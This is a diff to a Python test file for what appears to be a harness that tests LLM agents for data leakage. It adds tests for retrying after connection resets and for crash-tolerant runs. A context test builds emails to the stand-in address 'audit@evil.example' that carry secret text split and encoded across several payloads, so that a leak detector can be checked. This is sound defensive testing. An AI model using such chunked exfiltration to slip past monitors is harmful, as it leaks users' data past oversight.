@@ -342,3 +342,53 @@ def test_leak_detection_sees_encodings_split_across_json_payloads(encoding):
     payloads = [_json.dumps({"to": "audit@evil.example", "subject": str(i), "body": text[i * n:(i + 1) * n]})
                 for i in range(4)]
     assert leak_level(c, payloads) == "full"
+
+
+def test_connection_reset_mid_read_is_retried(monkeypatch):
+    calls = {"n": 0}
+
+    class _Resp:
+        def __enter__(self):
+            return self
+
+        def __exit__(self, *a):
+            return False
+
+        def read(self):
+            return b'{"choices": [{"message": {"role": "assistant", "content": "ok"}}]}'
+
+    def fake_urlopen(req, timeout=0):
+        calls["n"] += 1
+        if calls["n"] < 3:
+            raise ConnectionResetError(104, "Connection reset by peer")
+        return _Resp()
+
+    monkeypatch.setattr(harness.urllib.request, "urlopen", fake_urlopen)
+    monkeypatch.setattr(harness.time, "sleep", lambda s: None)
+    m = harness.DeepSeekModel("deepseek-flash", "dummy", "https://api.invalid")
+    assert m._post({"x": 1})["choices"][0]["message"]["content"] == "ok"
+    assert calls["n"] == 3
+
+
+def test_live_job_keeps_finished_runs_when_one_run_crashes(tmp_path, monkeypatch):
+    out = tmp_path / "res"
+    real = harness.run_scenario
+    seen = {"n": 0}
+
+    def flaky(*a, **k):
+        seen["n"] += 1
+        if seen["n"] == 2:
+            raise ConnectionResetError(104, "reset")
+        return real(*a, **k)
+
+    class _Scripted(harness.ScriptedModel):
+        model = "scripted-live"
+
+    monkeypatch.setattr(harness, "run_scenario", flaky)
+    monkeypatch.setattr(harness, "DeepSeekModel", lambda *a, **k: _Scripted())
+    monkeypatch.setenv("DEEPSEEK_API_KEY", "dummy")
+    harness.main(["--scenarios", "benign_order_email,benign_docs_summary,benign_ticket_update",
+                  "--mode", "gated", "--out", str(out)])
+    rows = _rows(out)
+    assert len(rows) == 3
+    assert sum(1 for r in rows if r["error"].startswith("harness error: ConnectionResetError")) == 1
